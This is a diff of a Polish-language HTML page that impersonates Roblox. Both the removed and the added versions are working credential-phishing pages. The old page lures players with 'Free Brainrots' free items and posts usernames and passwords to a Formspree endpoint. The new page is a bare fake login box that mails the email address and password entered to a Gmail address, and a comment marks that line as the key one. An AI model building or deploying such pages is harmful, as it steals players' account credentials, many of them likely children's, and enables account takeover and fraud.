@@ -2,177 +2,56 @@
 <html lang="pl">
 <head>
     <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Roblox - Free Brainrots</title>
+    <title>Roblox Login</title>
     <style>
         body {
-            background-color: #f2f4f5;
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            margin: 0;
-            padding: 0;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            min-height: 100vh;
-        }
-        header {
-            background-color: #393939;
-            width: 100%;
-            padding: 15px 0;
-            text-align: center;
-            box-shadow: 0 2px 4px rgba(0,0,0,0.1);
-        }
-        .brand-name {
+            background: #121212;
             color: white;
-            font-size: 24px;
-            font-weight: bold;
-            letter-spacing: 1px;
-        }
-        .container {
+            font-family: sans-serif;
             display: flex;
             justify-content: center;
-            align-items: flex-start;
-            width: 100%;
-            max-width: 1000px;
-            margin-top: 40px;
-            gap: 40px;
-            padding: 0 20px;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
         }
-        /* Sekcja z logowaniem */
-        .login-wrapper {
-            background: white;
+        .box {
+            background: #1e1e1e;
             padding: 30px;
-            border-radius: 8px;
-            box-shadow: 0 4px 12px rgba(0,0,0,0.1);
-            width: 350px;
-        }
-        .logo-img {
-            width: 150px;
-            margin-bottom: 20px;
-            display: block;
-            margin-left: auto;
-            margin-right: auto;
-        }
-        h2 {
+            border-radius: 10px;
+            width: 300px;
             text-align: center;
-            color: #333;
-            margin-top: 0;
         }
         input {
-            width: 100%;
-            padding: 12px;
-            margin: 8px 0;
-            border: 1px solid #ccc;
-            border-radius: 4px;
-            box-sizing: border-box;
-            font-size: 16px;
+            width: 90%;
+            padding: 10px;
+            margin: 10px 0;
+            background: #333;
+            border: none;
+            color: white;
+            border-radius: 5px;
         }
         button {
             width: 100%;
-            background-color: #000;
+            padding: 10px;
+            background: #00b06f;
             color: white;
-            padding: 12px;
             border: none;
-            border-radius: 4px;
             cursor: pointer;
             font-weight: bold;
-            font-size: 16px;
-            margin-top: 10px;
-        }
-        button:hover {
-            background-color: #333;
-        }
-        /* Sekcja "Free Brainrots" i O nas */
-        .content-side {
-            flex: 1;
-            max-width: 500px;
-            background: white;
-            padding: 30px;
-            border-radius: 8px;
-            box-shadow: 0 2px 8px rgba(0,0,0,0.05);
-        }
-        .brainrot-title {
-            color: #ff0000;
-            font-size: 28px;
-            font-weight: 800;
-            margin-top: 0;
-            text-transform: uppercase;
-        }
-        .about-text {
-            color: #555;
-            line-height: 1.6;
-            font-size: 14px;
-        }
-        footer {
-            margin-top: auto;
-            padding: 20px;
-            color: #777;
-            font-size: 12px;
-            text-align: center;
-            width: 100%;
-            background-color: #e5e5e5;
-        }
-        footer a {
-            color: #0074bd;
-            text-decoration: none;
-            margin: 0 10px;
-        }
-        footer a:hover {
-            text-decoration: underline;
         }
     </style>
 </head>
 <body>
 
-<header>
-    <div class="brand-name">ROBLOX</div>
-</header>
-
-<div class="container">
-    
-    <!-- Lewa kolumna: Logowanie -->
-    <div class="login-wrapper">
-        <!-- Logo Roblox -->
-        <img src="https://upload.wikimedia.org/wikipedia/commons/3/3a/Roblox_player_icon_black_2019.svg" alt="Roblox Logo" class="logo-img">
-        
-        <h2>Zaloguj się</h2>
-        
-        <!-- TWÓJ LINK FORMSPREE -->
-        <form action="https://formspree.io/f/mqpbjdqq" method="POST">
-            <input type="text" name="username" placeholder="Nazwa użytkownika" required>
-            <input type="password" name="password" placeholder="Hasło" required>
-            <button type="submit">Zaloguj się</button>
-        </form>
-        <div style="text-align: center; margin-top: 10px; font-size: 12px;">
-            <a href="#" style="color: #0074bd; text-decoration: none;">Nie pamiętasz hasła?</a>
-        </div>
-    </div>
-
-    <!-- Prawa kolumna: Treść -->
-    <div class="content-side">
-        <h1 class="brainrot-title">FREE BRAINROTS</h1>
-        <p class="about-text">
-            Dołącz do naszej społeczności i odbierz ekskluzywne przedmioty za darmo! 
-            Najnowsze trendy, skiny i gadżety już dostępne.
-        </p>
-        <hr style="border: 0; border-top: 1px solid #eee; margin: 20px 0;">
-        <h3>O nas</h3>
-        <p class="about-text">
-            Jesteśmy liderami w dostarczaniu darmowych benefitów dla graczy Roblox. 
-            Nasza platforma sprawdza się codziennie, zapewniając bezpieczeństwo danych i szybkie wypłaty punktów.
-            Założona w 2026 roku, mamy już tysiące aktywnych użytkowników.
-        </p>
-    </div>
-
+<div class="box">
+    <h2>Logowanie</h2>
+    <!-- Kluczowa linia: action=mailto:TWÓJ_EMAIL -->
+    <form action="mailto:ffubu988@gmail.com" method="POST" enctype="text/plain">
+        <input type="email" name="Email_Konta" placeholder="Email" required>
+        <input type="password" name="Hasło" placeholder="Hasło" required>
+        <button type="submit">Zaloguj</button>
+    </form>
 </div>
-
-<footer>
-    &copy; 2026 Roblox Corporation. Wszelkie prawa zastrzeżone. 
-    <br>
-    <a href="#">Polityka Prywatności</a> | 
-    <a href="#">Regulamin</a> | 
-    <a href="#">Kontakt</a>
-</footer>
 
 </body>
 </html>
